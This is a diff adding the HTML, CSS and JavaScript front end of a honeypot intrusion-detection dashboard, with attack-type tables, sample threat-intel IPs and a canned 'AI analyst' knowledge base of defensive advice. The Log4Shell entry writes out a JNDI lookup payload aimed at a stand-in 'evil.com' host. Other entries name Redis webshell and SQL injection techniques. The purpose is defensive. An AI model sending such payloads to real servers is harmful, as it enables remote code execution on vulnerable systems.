@@ -1,0 +1,1168 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>NEXUS IDS | Enterprise Threat Defense v6.0</title>
+  <script src="/socket.io/socket.io.js"></script>
+  <script src="https://cdn.jsdelivr.net/npm/chart.js"></script>
+  <style>
+    @import url('https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;600;700&family=Syne:wght@400;600;700;800&display=swap');
+    :root {
+      --cr: #ff2d55; --ch: #ff6b35; --cm: #ffd60a; --cl: #00d4aa; --ci: #00b4d8;
+      --bg0: #06070d; --bg1: #0d0f1a; --bg2: #141728; --bg3: #1c2035;
+      --bd: rgba(255,255,255,0.07); --bd2: rgba(255,255,255,0.13);
+      --tx: #e8eaf0; --txm: #9095b0; --txd: #4a5070;
+      --ac: #5e6ff5; --ac2: #00d4aa;
+      font-family: 'Syne', sans-serif;
+    }
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    body { background: var(--bg0); color: var(--tx); overflow-x: hidden; font-size: 13px; }
+    .mono { font-family: 'JetBrains Mono', monospace; }
+
+    /* ── HEADER ── */
+    .hdr {
+      background: var(--bg1); border-bottom: 1px solid var(--bd);
+      padding: 0 24px; height: 58px; display: flex; align-items: center;
+      justify-content: space-between; position: sticky; top: 0; z-index: 200;
+    }
+    .logo { display: flex; align-items: center; gap: 12px; }
+    .logo-shield {
+      width: 34px; height: 34px;
+      background: linear-gradient(135deg, var(--ac), var(--ci));
+      border-radius: 9px; display: flex; align-items: center;
+      justify-content: center; font-size: 17px;
+    }
+    .logo-name { font-size: 16px; font-weight: 800; letter-spacing: 0.5px; }
+    .logo-ver {
+      font-size: 10px; color: var(--txm); background: var(--bg3);
+      padding: 2px 9px; border-radius: 20px; margin-left: 8px;
+      font-family: 'JetBrains Mono', monospace;
+    }
+    .hdr-right { display: flex; align-items: center; gap: 12px; }
+    .threat-level {
+      font-size: 11px; padding: 4px 13px; border-radius: 20px;
+      font-weight: 700; font-family: 'JetBrains Mono', monospace;
+    }
+    .tl-critical { background: rgba(255,45,85,0.18); color: var(--cr); border: 1px solid rgba(255,45,85,0.4); }
+    .tl-high     { background: rgba(255,107,53,0.18); color: var(--ch); border: 1px solid rgba(255,107,53,0.4); }
+    .live-pill {
+      display: flex; align-items: center; gap: 6px;
+      background: rgba(255,45,85,0.10); border: 1px solid rgba(255,45,85,0.28);
+      padding: 5px 13px; border-radius: 20px;
+      font-size: 11px; font-family: 'JetBrains Mono', monospace;
+    }
+    .live-dot {
+      width: 7px; height: 7px; background: var(--cr);
+      border-radius: 50%; animation: blink 1.3s ease infinite;
+    }
+    @keyframes blink {
+      0%,100% { opacity:1; transform:scale(1); }
+      50%      { opacity:0.35; transform:scale(1.35); }
+    }
+
+    /* ── TICKER ── */
+    .ticker {
+      background: rgba(255,45,85,0.05); border-bottom: 1px solid rgba(255,45,85,0.14);
+      height: 30px; overflow: hidden; display: flex; align-items: center;
+    }
+    .ticker-label {
+      background: var(--cr); color: #fff; padding: 0 14px; height: 100%;
+      display: flex; align-items: center; font-size: 10px; font-weight: 700;
+      letter-spacing: 1px; font-family: 'JetBrains Mono', monospace;
+      white-space: nowrap; flex-shrink: 0;
+    }
+    .ticker-track { display: flex; animation: scroll 32s linear infinite; white-space: nowrap; }
+    @keyframes scroll { 0% { transform:translateX(0); } 100% { transform:translateX(-50%); } }
+    .ticker-item { padding: 0 22px; font-size: 11px; font-family: 'JetBrains Mono', monospace; color: var(--txm); }
+    .ticker-item span { color: var(--cr); }
+
+    /* ── STATS ── */
+    .stats { display: grid; grid-template-columns: repeat(6,1fr); gap: 13px; padding: 18px 24px; }
+    .stat {
+      background: var(--bg1); border: 1px solid var(--bd); border-radius: 11px;
+      padding: 15px; transition: all .2s; cursor: default;
+      position: relative; overflow: hidden;
+    }
+    .stat::before {
+      content: ''; position: absolute; top: 0; left: 0; right: 0; height: 2px;
+      background: var(--ac-color, var(--ac)); opacity: .65;
+    }
+    .stat:hover { border-color: var(--bd2); transform: translateY(-2px); }
+    .stat-lbl { font-size: 9px; color: var(--txm); text-transform: uppercase; letter-spacing: 1px; margin-bottom: 8px; font-family: 'JetBrains Mono', monospace; }
+    .stat-val  { font-size: 27px; font-weight: 800; color: var(--stat-color, var(--tx)); }
+    .stat-sub  { font-size: 10px; color: var(--txd); margin-top: 5px; font-family: 'JetBrains Mono', monospace; }
+    .stat-bar  { height: 2px; background: var(--bd); margin-top: 10px; border-radius: 1px; overflow: hidden; }
+    .stat-bar-fill { height: 100%; border-radius: 1px; background: var(--ac-color, var(--ac)); transition: width 1s; }
+
+    /* ── BLOCKED PANEL ── */
+    .blocked-panel {
+      margin: 0 24px 16px; background: rgba(255,45,85,0.05);
+      border: 1px solid rgba(255,45,85,0.25); border-radius: 11px;
+      overflow: hidden; display: none;
+    }
+    .blocked-hdr {
+      background: rgba(255,45,85,0.14); padding: 10px 18px;
+      display: flex; justify-content: space-between; align-items: center;
+      font-size: 11px; font-weight: 700; font-family: 'JetBrains Mono', monospace;
+    }
+    .blocked-list { padding: 10px 18px; display: flex; flex-wrap: wrap; gap: 8px; }
+    .blocked-ip {
+      background: rgba(255,45,85,0.14); border: 1px solid rgba(255,45,85,0.3);
+      border-radius: 6px; padding: 4px 11px; font-size: 11px;
+      font-family: 'JetBrains Mono', monospace; color: var(--cr);
+      display: flex; align-items: center; gap: 6px;
+    }
+    .blocked-ip::before { content: '■'; font-size: 7px; }
+
+    /* ── TABS ── */
+    .tabs { display: flex; padding: 0 24px; border-bottom: 1px solid var(--bd); gap: 4px; }
+    .tab {
+      padding: 11px 22px; background: transparent; border: none;
+      color: var(--txm); cursor: pointer; font-size: 12px;
+      font-weight: 700; letter-spacing: .5px; font-family: 'Syne', sans-serif;
+      border-bottom: 2px solid transparent; transition: all .2s;
+    }
+    .tab:hover { color: var(--tx); }
+    .tab.on    { color: var(--ac); border-bottom-color: var(--ac); }
+    .tab-pane  { display: none; padding: 20px 24px; }
+    .tab-pane.on { display: block; }
+
+    /* ── MAIN LAYOUT ── */
+    .main { display: grid; grid-template-columns: 1fr 345px; gap: 16px; }
+
+    /* ── PANELS ── */
+    .panel { background: var(--bg1); border: 1px solid var(--bd); border-radius: 11px; overflow: hidden; }
+    .panel-hdr {
+      padding: 13px 18px; border-bottom: 1px solid var(--bd);
+      display: flex; justify-content: space-between; align-items: center;
+    }
+    .panel-title { font-size: 11px; font-weight: 700; letter-spacing: 1px; font-family: 'JetBrains Mono', monospace; color: var(--txm); }
+    .filters { display: flex; gap: 6px; }
+    .fbtn {
+      background: var(--bg2); border: 1px solid var(--bd); color: var(--txm);
+      padding: 3px 11px; border-radius: 5px; font-size: 10px; cursor: pointer;
+      font-family: 'JetBrains Mono', monospace; transition: all .15s;
+    }
+    .fbtn:hover, .fbtn.on { background: var(--ac); border-color: var(--ac); color: #fff; }
+    .alert-scroll { max-height: 500px; overflow-y: auto; }
+    .alert-scroll::-webkit-scrollbar { width: 3px; }
+    .alert-scroll::-webkit-scrollbar-thumb { background: var(--bd2); }
+
+    /* ── ALERT ROWS ── */
+    .col-hdr, .arow {
+      display: grid;
+      grid-template-columns: 72px 80px 1fr 120px 82px 58px;
+      gap: 8px; padding: 10px 18px;
+      font-size: 11px; align-items: center;
+    }
+    .col-hdr { font-size: 9px; color: var(--txd); font-family: monospace; border-bottom: 1px solid var(--bd); padding: 7px 18px; }
+    .arow { border-bottom: 1px solid var(--bd); transition: background .15s; cursor: pointer; }
+    .arow:hover { background: var(--bg2); }
+    .arow.flash { animation: flashIn .55s ease; }
+    @keyframes flashIn { 0% { background: rgba(94,111,245,.22); } 100% { background: transparent; } }
+
+    .sev { display: inline-block; padding: 2px 7px; border-radius: 4px; font-size: 9px; font-weight: 700; font-family: 'JetBrains Mono', monospace; }
+    .sev-CRITICAL { background: rgba(255,45,85,0.20);  color: var(--cr); border: 1px solid rgba(255,45,85,0.4); }
+    .sev-HIGH     { background: rgba(255,107,53,0.20); color: var(--ch); border: 1px solid rgba(255,107,53,0.4); }
+    .sev-MEDIUM   { background: rgba(255,214,10,0.18); color: var(--cm); border: 1px solid rgba(255,214,10,0.35); }
+    .sev-LOW      { background: rgba(0,212,170,0.10);  color: var(--cl); border: 1px solid rgba(0,212,170,0.3); }
+    .sev-INFO     { background: rgba(0,180,216,0.10);  color: var(--ci); border: 1px solid rgba(0,180,216,0.3); }
+
+    .atype   { font-weight: 600; }
+    .ti-note { font-size: 9px; color: var(--cr); font-family: 'JetBrains Mono', monospace; }
+    .mitre   { font-size: 9px; color: var(--txd); font-family: 'JetBrains Mono', monospace; }
+    .atime   { color: var(--txd); font-family: 'JetBrains Mono', monospace; font-size: 10px; }
+
+    /* ── SIDEBAR ── */
+    .widget { background: var(--bg1); border: 1px solid var(--bd); border-radius: 11px; overflow: hidden; margin-bottom: 13px; }
+    .w-hdr {
+      padding: 12px 18px; border-bottom: 1px solid var(--bd);
+      font-size: 10px; font-weight: 700; letter-spacing: 1px;
+      font-family: 'JetBrains Mono', monospace; color: var(--txm);
+      display: flex; justify-content: space-between; align-items: center;
+    }
+    .w-body { padding: 12px 18px; }
+    .att-row { display: flex; justify-content: space-between; align-items: center; padding: 8px 0; border-bottom: 1px solid var(--bd); }
+    .att-row:last-child { border: none; }
+    .att-ip  { font-family: 'JetBrains Mono', monospace; font-size: 11px; }
+    .att-cnt { font-size: 11px; color: var(--cr); font-weight: 700; font-family: 'JetBrains Mono', monospace; }
+    .bar-wrap { height: 3px; background: var(--bd); border-radius: 2px; margin-top: 3px; overflow: hidden; }
+    .bar-fill { height: 100%; border-radius: 2px; background: linear-gradient(90deg, var(--cr), var(--ch)); }
+    .type-row { display: flex; justify-content: space-between; padding: 6px 0; border-bottom: 1px solid var(--bd); align-items: center; }
+    .type-row:last-child { border: none; }
+
+    /* ── AI ANALYST ── */
+    .ai-panel { background: var(--bg1); border: 1px solid var(--bd); border-radius: 11px; overflow: hidden; margin-bottom: 13px; }
+    .ai-hdr {
+      padding: 12px 18px; border-bottom: 1px solid var(--bd);
+      font-size: 10px; font-weight: 700; letter-spacing: 1px;
+      font-family: 'JetBrains Mono', monospace; color: var(--txm);
+      display: flex; align-items: center; gap: 8px;
+    }
+    .ai-dot { width: 8px; height: 8px; background: var(--ac2); border-radius: 50%; animation: blink 2s infinite; }
+    .ai-msgs { max-height: 210px; overflow-y: auto; padding: 12px 18px; }
+    .ai-msgs::-webkit-scrollbar { width: 3px; }
+    .ai-msgs::-webkit-scrollbar-thumb { background: var(--bd2); }
+    .ai-msg { margin-bottom: 10px; font-size: 11px; line-height: 1.65; }
+    .ai-msg .tag { font-family: 'JetBrains Mono', monospace; font-size: 9px; font-weight: 700; padding: 1px 6px; border-radius: 3px; margin-right: 5px; }
+    .ai-msg.alert-msg .tag { background: rgba(255,45,85,0.2);  color: var(--cr); }
+    .ai-msg.info-msg  .tag { background: rgba(94,111,245,0.2); color: var(--ac); }
+    .ai-msg.warn-msg  .tag { background: rgba(255,214,10,0.2); color: var(--cm); }
+    .ai-input-wrap { padding: 10px 13px; border-top: 1px solid var(--bd); display: flex; gap: 8px; }
+    .ai-input {
+      flex: 1; background: var(--bg2); border: 1px solid var(--bd);
+      border-radius: 6px; padding: 7px 11px; color: var(--tx);
+      font-size: 11px; font-family: 'JetBrains Mono', monospace; outline: none;
+    }
+    .ai-input:focus { border-color: var(--ac); }
+    .ai-send {
+      background: var(--ac); border: none; color: #fff;
+      padding: 7px 13px; border-radius: 6px; cursor: pointer;
+      font-size: 11px; font-weight: 700; transition: opacity .15s;
+    }
+    .ai-send:hover { opacity: .8; }
+
+    /* ── ACTION BUTTONS ── */
+    .action-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 8px; margin-bottom: 13px; }
+    .abtn {
+      background: var(--bg2); border: 1px solid var(--bd); color: var(--tx);
+      padding: 9px 10px; border-radius: 7px; cursor: pointer;
+      font-size: 11px; font-weight: 700; font-family: 'Syne', sans-serif;
+      transition: all .15s; text-align: center;
+    }
+    .abtn:hover        { border-color: var(--ac); color: var(--ac); }
+    .abtn.danger:hover { border-color: var(--cr); color: var(--cr); }
+    .status-row { display: flex; justify-content: space-between; align-items: center; padding: 7px 0; border-bottom: 1px solid var(--bd); font-size: 11px; }
+    .status-row:last-child { border: none; }
+    .status-on   { color: var(--cl); font-family: 'JetBrains Mono', monospace; font-size: 10px; }
+    .status-info { color: var(--ci); font-family: 'JetBrains Mono', monospace; font-size: 10px; }
+
+    /* ── ANALYTICS ── */
+    .analytics-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 16px; }
+
+    /* ── INTEL ── */
+    .intel-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 16px; }
+    .ip-row { display: flex; justify-content: space-between; align-items: center; padding: 8px 0; border-bottom: 1px solid var(--bd); }
+    .ip-row:last-child { border: none; }
+    .risk-badge { font-size: 9px; font-weight: 700; padding: 2px 7px; border-radius: 4px; font-family: 'JetBrains Mono', monospace; }
+    .risk-CRITICAL { background: rgba(255,45,85,0.2);  color: var(--cr); }
+    .risk-HIGH     { background: rgba(255,107,53,0.2); color: var(--ch); }
+    .risk-MEDIUM   { background: rgba(255,214,10,0.2); color: var(--cm); }
+
+    /* ── GEO MAP ── */
+    .geo-panel { position: relative; height: 210px; background: var(--bg2); border-radius: 9px; overflow: hidden; margin-top: 8px; }
+    .map-grid {
+      position: absolute; inset: 0;
+      background-image: linear-gradient(var(--bd) 1px,transparent 1px), linear-gradient(90deg,var(--bd) 1px,transparent 1px);
+      background-size: 30px 30px; opacity: .45;
+    }
+    .attack-dot { position: absolute; width: 9px; height: 9px; border-radius: 50%; cursor: pointer; transition: transform .2s; }
+    .attack-dot::after {
+      content: ''; position: absolute;
+      width: 22px; height: 22px; border-radius: 50%; border: 1px solid;
+      top: -6px; left: -6px; opacity: 0; animation: ripple 2.2s ease infinite;
+    }
+    @keyframes ripple { 0% { opacity:.5; transform:scale(.5); } 100% { opacity:0; transform:scale(2.2); } }
+    .dot-cr { background: var(--cr); } .dot-cr::after { border-color: var(--cr); }
+    .dot-ch { background: var(--ch); } .dot-ch::after { border-color: var(--ch); }
+    .dot-cl { background: var(--cl); } .dot-cl::after { border-color: var(--cl); }
+    .dot-tip {
+      position: absolute; background: var(--bg1); border: 1px solid var(--bd2);
+      border-radius: 7px; padding: 6px 11px; font-size: 10px;
+      font-family: 'JetBrains Mono', monospace; pointer-events: none;
+      z-index: 10; white-space: nowrap; display: none;
+    }
+
+    /* ── REPLAY ── */
+    .replay-item { display: flex; align-items: flex-start; gap: 10px; padding: 10px 0; border-bottom: 1px solid var(--bd); }
+    .replay-item:last-child { border: none; }
+    .replay-icon { width: 28px; height: 28px; border-radius: 6px; display: flex; align-items: center; justify-content: center; font-size: 13px; flex-shrink: 0; }
+    .ri-cr { background: rgba(255,45,85,0.15); }
+    .ri-ch { background: rgba(255,107,53,0.15); }
+    .ri-cl { background: rgba(0,212,170,0.10); }
+    .replay-type { font-size: 11px; font-weight: 600; }
+    .replay-meta { font-size: 10px; color: var(--txm); font-family: 'JetBrains Mono', monospace; margin-top: 2px; }
+
+    /* ── RESPONSIVE ── */
+    @media (max-width: 1200px) {
+      .main { grid-template-columns: 1fr; }
+      .stats { grid-template-columns: repeat(3,1fr); }
+      .analytics-grid, .intel-grid { grid-template-columns: 1fr; }
+    }
+  </style>
+</head>
+<body>
+
+<!-- HEADER -->
+<div class="hdr">
+  <div class="logo">
+    <div class="logo-shield">🛡</div>
+    <div>
+      <span class="logo-name">NEXUS IDS</span>
+      <span class="logo-ver">ENTERPRISE v6.0</span>
+    </div>
+  </div>
+  <div class="hdr-right">
+    <div id="threatLevel" class="threat-level tl-critical">THREAT: CRITICAL</div>
+    <div class="live-pill"><div class="live-dot"></div>LIVE · AI · HONEYPOT</div>
+  </div>
+</div>
+
+<!-- TICKER -->
+<div class="ticker">
+  <div class="ticker-label">▶ ALERT</div>
+  <div class="ticker-track" id="tickerTrack"></div>
+</div>
+
+<!-- STATS -->
+<div class="stats" id="statsGrid"></div>
+
+<!-- BLOCKED IPs PANEL -->
+<div class="blocked-panel" id="blockedPanel">
+  <div class="blocked-hdr">
+    <span>🚫 AUTO-BLOCKED IPs — Email + Slack Notified</span>
+    <span id="blockedCount2" style="color:var(--cr)">0 IPs</span>
+  </div>
+  <div class="blocked-list" id="blockedListItems"></div>
+</div>
+
+<!-- TABS -->
+<div class="tabs">
+  <button class="tab on"  data-t="threats">⬡ LIVE THREATS</button>
+  <button class="tab"     data-t="analytics">◈ ANALYTICS</button>
+  <button class="tab"     data-t="intel">⬟ THREAT INTEL</button>
+  <button class="tab"     data-t="replay">▶ REPLAY</button>
+</div>
+
+<!-- ═══════════════ THREATS TAB ═══════════════ -->
+<div id="tab-threats" class="tab-pane on">
+  <div class="main">
+
+    <!-- Alert Feed -->
+    <div class="panel">
+      <div class="panel-hdr">
+        <div class="panel-title">REAL-TIME THREAT FEED <span id="alertCount" style="color:var(--ac)"></span></div>
+        <div class="filters" id="filterBtns">
+          <button class="fbtn on" data-f="ALL">ALL</button>
+          <button class="fbtn" data-f="CRITICAL">CRITICAL</button>
+          <button class="fbtn" data-f="HIGH">HIGH</button>
+          <button class="fbtn" data-f="MEDIUM">MEDIUM</button>
+          <button class="fbtn" data-f="LOW">LOW</button>
+        </div>
+      </div>
+      <div class="col-hdr">
+        <span>SEV</span><span>ALERT ID</span><span>ATTACK TYPE / MITRE</span>
+        <span>SOURCE IP</span><span>SERVICE</span><span>TIME</span>
+      </div>
+      <div class="alert-scroll" id="alertsTable"></div>
+    </div>
+
+    <!-- Sidebar -->
+    <div class="sidebar">
+
+      <!-- AI Analyst -->
+      <div class="ai-panel">
+        <div class="ai-hdr"><div class="ai-dot"></div>AI THREAT ANALYST</div>
+        <div class="ai-msgs" id="aiMsgs"></div>
+        <div class="ai-input-wrap">
+          <input class="ai-input" id="aiInput" placeholder="Ask about threats…" />
+          <button class="ai-send" id="aiSendBtn">ASK</button>
+        </div>
+      </div>
+
+      <!-- Top Attackers -->
+      <div class="widget">
+        <div class="w-hdr"><span>🌍 TOP ATTACKERS</span><span id="attackerCount" style="color:var(--cr)">0</span></div>
+        <div class="w-body" id="topAttackers"></div>
+      </div>
+
+      <!-- Attack Types -->
+      <div class="widget">
+        <div class="w-hdr">🎯 ATTACK TYPE DISTRIBUTION</div>
+        <div class="w-body" id="attackTypes"></div>
+      </div>
+
+      <!-- System Status -->
+      <div class="widget">
+        <div class="w-hdr">🛡 SYSTEM STATUS</div>
+        <div class="w-body">
+          <div class="action-grid">
+            <button class="abtn"        onclick="exportReport()">↓ EXPORT</button>
+            <button class="abtn danger" onclick="clearAlerts()">✕ CLEAR</button>
+            <button class="abtn"        onclick="startReplay()">▶ REPLAY</button>
+            <button class="abtn"        onclick="switchTab('intel')">⬟ INTEL</button>
+          </div>
+          <div class="status-row"><span>Honeypot Ports</span>    <span class="status-on">11 ACTIVE</span></div>
+          <div class="status-row"><span>Email Alerts</span>       <span class="status-on">ENABLED</span></div>
+          <div class="status-row"><span>Slack Webhook</span>      <span class="status-on">CONNECTED</span></div>
+          <div class="status-row"><span>MITRE ATT&amp;CK</span>  <span class="status-info">MAPPED</span></div>
+          <div class="status-row"><span>Threat Intel Feed</span>  <span class="status-info">LIVE</span></div>
+          <div class="status-row"><span>Auto-Block</span>         <span class="status-on">AFTER 3 HITS</span></div>
+          <div class="status-row"><span>Blocked IPs</span>
+            <span id="blockedCount" style="color:var(--cr);font-family:monospace;font-size:10px;">0</span>
+          </div>
+        </div>
+      </div>
+
+    </div>
+  </div>
+</div>
+
+<!-- ═══════════════ ANALYTICS TAB ═══════════════ -->
+<div id="tab-analytics" class="tab-pane">
+  <div class="analytics-grid">
+    <div class="panel">
+      <div class="panel-hdr"><div class="panel-title">📈 HOURLY ATTACK VOLUME</div></div>
+      <div style="padding:18px;position:relative;height:210px;">
+        <canvas id="hourlyChart"></canvas>
+      </div>
+    </div>
+    <div class="panel">
+      <div class="panel-hdr"><div class="panel-title">🥧 SEVERITY BREAKDOWN</div></div>
+      <div style="padding:18px;display:flex;gap:20px;align-items:center;">
+        <div style="position:relative;height:165px;width:165px;flex-shrink:0;">
+          <canvas id="sevChart"></canvas>
+        </div>
+        <div id="sevLegend" style="flex:1;font-size:11px;display:flex;flex-direction:column;gap:9px;"></div>
+      </div>
+    </div>
+    <div class="panel">
+      <div class="panel-hdr"><div class="panel-title">📊 ATTACK TIMELINE</div></div>
+      <div style="padding:16px;max-height:210px;overflow-y:auto;" id="timelineList"></div>
+    </div>
+    <div class="panel">
+      <div class="panel-hdr"><div class="panel-title">📋 DETECTION METRICS</div></div>
+      <div style="padding:16px;">
+        <div style="display:grid;grid-template-columns:1fr 1fr;gap:10px;" id="metricsGrid"></div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ═══════════════ INTEL TAB ═══════════════ -->
+<div id="tab-intel" class="tab-pane">
+  <div class="intel-grid">
+    <div class="panel">
+      <div class="panel-hdr"><div class="panel-title">🕵 THREAT INTEL FEEDS</div></div>
+      <div style="padding:16px;" id="intelFeeds"></div>
+    </div>
+    <div class="panel">
+      <div class="panel-hdr"><div class="panel-title">⚠ KNOWN MALICIOUS IPs</div></div>
+      <div style="padding:16px;" id="maliciousIPs"></div>
+    </div>
+    <div class="panel" style="grid-column:1/-1;">
+      <div class="panel-hdr"><div class="panel-title">🌍 GLOBAL ATTACK ORIGIN MAP</div></div>
+      <div style="padding:16px;">
+        <div class="geo-panel" id="geoMap">
+          <div class="map-grid"></div>
+          <div class="dot-tip" id="dotTip"></div>
+        </div>
+        <div style="display:flex;gap:18px;margin-top:10px;font-size:10px;font-family:monospace;color:var(--txm);">
+          <span style="display:flex;align-items:center;gap:5px;"><span style="width:8px;height:8px;border-radius:50%;background:var(--cr);display:inline-block;"></span>CRITICAL</span>
+          <span style="display:flex;align-items:center;gap:5px;"><span style="width:8px;height:8px;border-radius:50%;background:var(--ch);display:inline-block;"></span>HIGH</span>
+          <span style="display:flex;align-items:center;gap:5px;"><span style="width:8px;height:8px;border-radius:50%;background:var(--cl);display:inline-block;"></span>MED / LOW</span>
+        </div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ═══════════════ REPLAY TAB ═══════════════ -->
+<div id="tab-replay" class="tab-pane">
+  <div class="panel" style="max-width:720px;">
+    <div class="panel-hdr">
+      <div class="panel-title">🎬 RECORDED ATTACK SEQUENCES</div>
+      <div style="display:flex;gap:8px;">
+        <button class="fbtn on" onclick="startReplay()">▶ REPLAY</button>
+        <button class="fbtn"    onclick="clearReplay()">✕ CLEAR</button>
+      </div>
+    </div>
+    <div style="padding:16px;max-height:520px;overflow-y:auto;" id="replayList"></div>
+  </div>
+</div>
+
+<script>
+// ══════════════════════════════════════════════════
+//  NEXUS IDS — Front-End Engine
+//  Works in two modes:
+//   1. LIVE  — Socket.io connected to your Node backend
+//   2. DEMO  — Self-simulating (used when backend offline)
+// ══════════════════════════════════════════════════
+
+/* ── static reference data ── */
+const ATTACK_TYPES = [
+  {t:'SSH Credential Brute Force',   s:'CRITICAL', m:'T1110', svc:'SSH',      port:22},
+  {t:'Redis Unauthorized Access',    s:'CRITICAL', m:'T1021', svc:'Redis',    port:6379},
+  {t:'SQL Injection Probe',          s:'CRITICAL', m:'T1190', svc:'MySQL',    port:3306},
+  {t:'RDP Exploitation Attempt',     s:'CRITICAL', m:'T1210', svc:'RDP',      port:3389},
+  {t:'phpMyAdmin Exploit',           s:'CRITICAL', m:'T1190', svc:'HTTP',     port:80},
+  {t:'Multi-Port Reconnaissance',    s:'HIGH',     m:'T1046', svc:'HTTP',     port:80},
+  {t:'Sensitive File Enum (.env)',   s:'HIGH',     m:'T1552', svc:'HTTP',     port:8080},
+  {t:'FTP Anonymous Login Attempt',  s:'HIGH',     m:'T1078', svc:'FTP',      port:21},
+  {t:'Telnet Banner Grab',           s:'HIGH',     m:'T1046', svc:'Telnet',   port:23},
+  {t:'PostgreSQL Auth Bypass',       s:'HIGH',     m:'T1078', svc:'PgSQL',    port:5432},
+  {t:'HTTP Directory Traversal',     s:'MEDIUM',   m:'T1083', svc:'HTTP',     port:80},
+  {t:'Slow-Loris DoS Pattern',       s:'MEDIUM',   m:'T1499', svc:'HTTPS',    port:443},
+  {t:'HTTPS-Alt Port Scan',          s:'MEDIUM',   m:'T1046', svc:'HTTPS-Alt',port:8443},
+  {t:'Connection Attempt',           s:'LOW',      m:'T1046', svc:'TCP',      port:80},
+  {t:'Port Scan (Stealth SYN)',       s:'LOW',      m:'T1046', svc:'TCP',      port:8443},
+];
+
+const COUNTRIES = [
+  {n:'China',         f:'🇨🇳', r:40, x:78, y:38},
+  {n:'Russia',        f:'🇷🇺', r:25, x:58, y:20},
+  {n:'United States', f:'🇺🇸', r:10, x:16, y:34},
+  {n:'Brazil',        f:'🇧🇷', r:8,  x:28, y:67},
+  {n:'Netherlands',   f:'🇳🇱', r:6,  x:48, y:21},
+  {n:'Germany',       f:'🇩🇪', r:5,  x:50, y:24},
+  {n:'South Korea',   f:'🇰🇷', r:4,  x:82, y:37},
+  {n:'India',         f:'🇮🇳', r:2,  x:70, y:47},
+];
+
+const THREAT_INTEL = [
+  {ip:'185.130.5.253',  name:'Mass Port Scanner',    risk:'CRITICAL'},
+  {ip:'45.155.205.233', name:'Mirai Botnet C2',       risk:'CRITICAL'},
+  {ip:'91.108.4.0',     name:'Data Exfil Host',       risk:'CRITICAL'},
+  {ip:'94.102.61.78',   name:'Malware Dropper',       risk:'HIGH'},
+  {ip:'5.188.86.0',     name:'APT Actor',             risk:'HIGH'},
+  {ip:'185.220.101.1',  name:'Tor Exit Node',         risk:'MEDIUM'},
+];
+
+// ══════════════════════════════════════════════════════════════
+//  AI ANALYST KNOWLEDGE BASE
+//  Loaded inline — no fetch required. Mirrors knowledge_base.json.
+// ══════════════════════════════════════════════════════════════
+const KB = {
+  query_patterns: {
+    ssh:        'SSH Credential Brute Force is the most common attack on this honeypot. Attackers use Hydra/Medusa with leaked credential databases. Top tried usernames: root, admin, ubuntu, pi, oracle. Defense: disable password auth (PasswordAuthentication no in sshd_config), deploy fail2ban (ban after 3 failures), use SSH keys only.',
+    redis:      'Redis Unauthorized Access is CRITICAL. Redis was designed for trusted internal networks — exposing port 6379 publicly is a severe misconfiguration. Attackers run CONFIG SET to write webshells to /var/www/html, or SLAVEOF to exfiltrate your database to their server. Fix immediately: bind 127.0.0.1 in redis.conf, set requirepass, firewall port 6379.',
+    sql:        'SQL Injection probes targeting your web app. Attackers test for vulnerable input parameters using UNION SELECT, OR 1=1, and SLEEP() payloads. Risk: full database dump, auth bypass, file read/write. Fix: use parameterized queries (prepared statements) — NEVER string concatenation. ORMs protect you by default.',
+    rdp:        'RDP (port 3389) is the #1 ransomware entry vector — responsible for 85% of ransomware incidents. Attackers brute-force credentials or exploit BlueKeep (CVE-2019-0708). Fix: NEVER expose RDP to internet. Use a VPN gateway. Enable NLA (Network Level Authentication). Patch BlueKeep immediately.',
+    block:      'NEXUS IDS auto-blocks after 3 attack attempts from the same IP. The IP is added to a Set and all future connections are dropped with 403. For production hardening: persist blocked IPs to database, write actual iptables/ufw rules via fail2ban, and integrate with cloud WAF for subnet-level blocking.',
+    scan:       'Port scanning detected — an attacker is mapping your exposed services. Masscan can scan the entire internet in under 6 minutes. Your honeypot records every probe. This is the Reconnaissance phase (MITRE T1046) — precursor to targeted exploitation. The geographic spread suggests automated scanners, not a targeted human attacker.',
+    log4shell:  'Log4Shell (CVE-2021-44228) is a CVSS 10.0 vulnerability in Apache Log4j2. Any Java app using Log4j2 before 2.17.1 is vulnerable. Attacker sends ${jndi:ldap://evil.com/x} in any logged field — the server fetches and executes attacker Java code. Exploited within hours of disclosure in Dec 2021. Patch: upgrade Log4j2 to 2.17.1+.',
+    ransomware: 'Ransomware typically enters via RDP brute-force or phishing, spreads laterally via SMB (EternalBlue MS17-010), disables backups, exfiltrates data, then encrypts. WannaCry caused $4B in damage. Defense: offline air-gapped backups, network segmentation, disable SMBv1, patch RDP, user phishing training.',
+    wordpress:  'WordPress powers 43% of all websites — prime target. Main vectors: xmlrpc.php bypasses fail2ban (allows unlimited auth attempts in one request), outdated plugins with known CVEs, user enumeration via /?author=1 or /wp-json/wp/v2/users. Defense: disable xmlrpc.php, keep ALL plugins updated, use Wordfence.',
+    report:     'Session threat summary: Critical alerts indicate active exploitation against Redis (webshell attempts), MySQL (auth bypass), and SSH (credential stuffing). Pattern suggests coordinated automated scanning rather than targeted attack. Top source: China-origin scanner clusters. Immediate actions: 1) Firewall all database ports, 2) Disable SSH password auth, 3) Set Redis requirepass.',
+    summary:    'Current session shows sustained attack activity across all monitored services. SSH brute-force and Redis unauthorized access are highest-volume vectors. Geographic distribution shows Chinese and Russian scanner clusters dominating. Auto-block has been effective — check the blocked IPs panel. Analytics tab shows hourly distribution.',
+    mitre:      'MITRE ATT&CK is a globally-accessible knowledge base of adversary tactics and techniques. This dashboard maps each attack: T1110=Brute Force, T1046=Network Scanning, T1190=Exploit Public App, T1021=Remote Services, T1552=Unsecured Credentials. Standardizes reporting and correlates with global threat intelligence.',
+    email:      'Email alerts fire for CRITICAL and HIGH events via Nodemailer SMTP. Configure SMTP_USER and SMTP_PASS in .env. For Gmail: enable 2FA → Google Account → Security → App Passwords → generate 16-char password. The throttle (default 60s) prevents alert spam from repeat offenders.',
+    slack:      'Slack delivers real-time rich notifications to your security channel. Team sees attack details on mobile instantly — much faster than email. Setup: api.slack.com/apps → Create App → Incoming Webhooks → Add to Workspace → copy webhook URL → set SLACK_WEBHOOK_URL in .env.',
